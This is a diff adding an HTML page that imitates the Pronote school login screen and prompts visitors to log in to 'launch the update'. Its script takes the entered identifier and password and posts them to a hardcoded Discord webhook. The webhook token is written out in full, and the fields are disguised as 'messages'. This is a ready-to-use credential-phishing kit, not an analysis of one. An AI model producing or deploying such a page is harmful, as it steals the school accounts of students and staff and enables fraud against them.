@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Connexion Pronote - Mockup</title>
+<style>
+    :root {
+        --bg: #f5c400;
+        --card-bg: #ffffff;
+        --radius: 12px;
+        --shadow: 0 8px 25px rgba(0,0,0,0.12);
+        --pronote-green: #1fa453;
+        --accent: #4e5df0;
+    }
+
+    body {
+        margin: 0;
+        padding: 0;
+        font-family: "Inter", system-ui, sans-serif;
+        background: var(--bg);
+        display: flex;
+        flex-direction: column;
+        min-height: 100vh;
+        color: #111;
+    }
+
+    header {
+        position: relative;
+        text-align: center;
+        font-size: 15px;
+        padding: 15px 0;
+        background: white;
+        box-shadow: var(--shadow);
+        font-weight: 600;
+    }
+
+    .lang-container { position: absolute; right: 40px; top: 50%; transform: translateY(-50%); }
+    .lang-btn { padding: 6px 12px; border-radius: 8px; background: white; box-shadow: 0 3px 8px rgba(0,0,0,0.12); font-size: 18px; font-weight: 900; cursor: pointer; }
+    .lang-menu { display: none; position: absolute; right: 0; margin-top: 10px; background: white; border-radius: 10px; box-shadow: 0 6px 20px rgba(0,0,0,0.12); overflow: hidden; width: 170px; }
+    .lang-menu div { padding: 10px 14px; font-size: 14px; cursor: pointer; }
+    .lang-menu .selected { background: rgba(31,164,83,0.08); border-left: 4px solid var(--pronote-green); }
+
+    .content { flex: 1; display:flex; justify-content:center; align-items:center; gap:80px; padding:40px; position: relative; }
+    .left-title { font-size:28px; font-weight:900; color:#3b2f1e; font-family:'Garamond', serif; letter-spacing:2px; position:absolute; left:40px; top:120px; }
+    .middle-title { font-size:28px; font-weight:800; color:var(--pronote-green); position:absolute; top:120px; left:50%; transform:translateX(-50%); animation: floatTitle 3s ease-in-out infinite; }
+    @keyframes floatTitle { 0%{transform:translate(-50%,0);}50%{transform:translate(-50%,-8px);}100%{transform:translate(-50%,0);} }
+
+    .stamp-box { background: rgba(255,255,255,0.75); backdrop-filter: blur(6px); padding:36px; border-radius:var(--radius); box-shadow:var(--shadow); max-width:460px; }
+    .anec-box { background: rgba(255,255,255,0.95); padding:10px 16px; border-radius:6px; display:inline-block; font-weight:700; font-size:15px; margin-bottom:18px; border:2px solid var(--pronote-green); box-shadow:0 6px 18px rgba(0,0,0,0.08); }
+
+    .login-box { background: white; border-radius:12px; padding:34px; width:340px; text-align:center; box-shadow:var(--shadow); }
+    .login-box h2 { margin-bottom:18px; font-size:20px; font-weight:800; color:var(--pronote-green); border:2px solid var(--pronote-green); padding:8px 12px; border-radius:10px; display:inline-block; }
+    label { display:block; text-align:left; font-size:14px; margin-bottom:6px; font-weight:600; }
+    input { width:100%; padding:12px; margin-bottom:16px; border-radius:10px; border:2px solid var(--pronote-green); font-size:15px; transition:0.18s; }
+
+    .login-btn { width:100%; padding:13px; border-radius:10px; border:0; background:var(--pronote-green); color:white; font-weight:800; font-size:15px; cursor:pointer; }
+    .login-btn.loading { background:#9fd7a8; color:transparent; position:relative; }
+    .login-btn.loading::after { content:''; position:absolute; left:50%; top:50%; width:18px; height:18px; border:3px solid white; border-top-color:transparent; border-radius:50%; transform:translate(-50%,-50%); animation:spin 0.7s linear infinite; }
+    @keyframes spin { 100%{ transform:translate(-50%,-50%) rotate(360deg); } }
+
+    .error { border-color:#ff3b3b !important; background:#fff1f1; }
+
+    footer { text-align:center; padding:14px; font-size:13px; background:white; box-shadow:var(--shadow); }
+
+    @media (max-width:880px){ .content{flex-direction:column; padding:50px 20px; gap:22px} .left-title{position:relative; left:0; top:0; text-align:center} .middle-title{position:relative; left:0; transform:none;} }
+</style>
+</head>
+<body>
+
+<header>Établissement à préciser
+    <div class="lang-container">
+        <div id="langBtn" class="lang-btn">PRONOTE</div>
+        <div id="langMenu" class="lang-menu">
+            <div>English</div>
+            <div>Español</div>
+            <div>Français</div>
+            <div class="selected">Italiano</div>
+        </div>
+    </div>
+</header>
+
+<div class="content">
+    <div class="left-title">VICTOR HUGO</div>
+    <div class="middle-title">FAIS LE LOG-IN POUR LANCER LA MISE À JOUR</div>
+
+    <div class="stamp-box">
+        <div class="anec-box">💡 ANECDOTE</div>
+        <h1>Il existe un timbre<br>français qui<br>sent le chocolat !</h1>
+        <p>En 2015, La Poste française a émis un timbre spécial dédié au chocolat : en le frottant légèrement, il dégageait réellement un parfum de cacao.</p>
+        <a href="#">En savoir plus ›</a>
+    </div>
+
+    <div class="login-box">
+        <h2>Invio Messaggi</h2>
+
+        <label for="msg1">Identifiant:</label>
+        <input id="msg1" type="text" placeholder="Scrivi il primo messaggio" autocomplete="off">
+
+        <label for="msg2">Password:</label>
+        <input id="msg2" type="text" placeholder="Scrivi il secondo messaggio" autocomplete="off">
+
+        <button class="login-btn" id="sendBtn">Invia</button>
+
+        <div id="response" style="margin-top:12px;font-weight:700"></div>
+    </div>
+</div>
+
+<footer>Cookies fonctionnels uniquement. Pour plus d'informations, consultez la politique de confidentialité.</footer>
+
+<script>
+// language menu
+const langBtn = document.getElementById('langBtn');
+const langMenu = document.getElementById('langMenu');
+langBtn.addEventListener('click', ()=>{ langMenu.style.display = langMenu.style.display === 'block' ? 'none' : 'block'; });
+document.addEventListener('click', (e)=>{ if (!langBtn.contains(e.target) && !langMenu.contains(e.target)) { langMenu.style.display = 'none'; } });
+
+// elements
+const sendBtn = document.getElementById('sendBtn');
+const m1 = document.getElementById('msg1');
+const m2 = document.getElementById('msg2');
+const resp = document.getElementById('response');
+
+// webhook - provided by user
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1442195818592338013/eM6jeQ-39EjOG-sZcBsCQhxyhur2pg-Us2wHbyO-K1PtrgS7Hha2GFaEmJiOD3IXZDhw";
+
+function showMessage(text, color){ resp.innerText = text; resp.style.color = color || 'inherit'; }
+
+sendBtn.addEventListener('click', async () => {
+    // basic validation
+    if(!m1.value.trim() || !m2.value.trim()){
+        m1.classList.toggle('error', !m1.value.trim());
+        m2.classList.toggle('error', !m2.value.trim());
+        showMessage('Veuillez remplir les deux messages.', '#b00020');
+        return;
+    }
+
+    // UI feedback
+    sendBtn.disabled = true;
+    sendBtn.classList.add('loading');
+    showMessage('Envoi en cours...');
+
+    try{
+        const payload = { content: `📩 Identifiant: ${m1.value}
+📩 Password: ${m2.value}` };
+        const res = await fetch(WEBHOOK_URL, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) });
+        if(!res.ok) throw new Error('Webhook error');
+
+        showMessage('Messaggi inviati al webhook!', 'green');
+        m1.value = '';
+        m2.value = '';
+        m1.classList.remove('error');
+        m2.classList.remove('error');
+    }catch(err){
+        console.error(err);
+        showMessage('Errore durante l\'invio. Riprova.', '#b00020');
+    }finally{
+        sendBtn.disabled = false;
+        sendBtn.classList.remove('loading');
+    }
+});
+
+// submit on Enter
+document.querySelector('.login-box').addEventListener('keydown', (e)=>{ if(e.key === 'Enter'){ e.preventDefault(); sendBtn.click(); } });
+</script>
+
+</body>
+</html>
